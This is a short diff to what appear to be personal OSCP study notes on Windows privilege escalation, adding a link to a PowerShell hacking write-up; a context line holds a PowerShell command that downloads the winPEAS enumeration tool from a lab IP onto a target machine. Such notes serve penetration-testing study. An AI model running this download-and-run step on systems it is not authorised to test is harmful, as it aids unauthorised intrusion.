@@ -103,6 +103,9 @@ powershell -c wget "http://10.4.3.98/winPEAS.exe" -outfile "winPEAS.exe"
 
 https://www.addictivetips.com/windows-tips/look-up-registry-values-from-command-prompt-on-windows-10/
 
+### Hacking with Powershell
+https://github.com/A1vinSmith/OSCP-PWK/blob/5fa998f0b96e3f541e265a6640e63d540a72ca99/TryHackMe/Hacking%20with%20Powershell.md
+
 ***
 # Automated Script
 https://www.hackingarticles.in/window-privilege-escalation-automated-script/
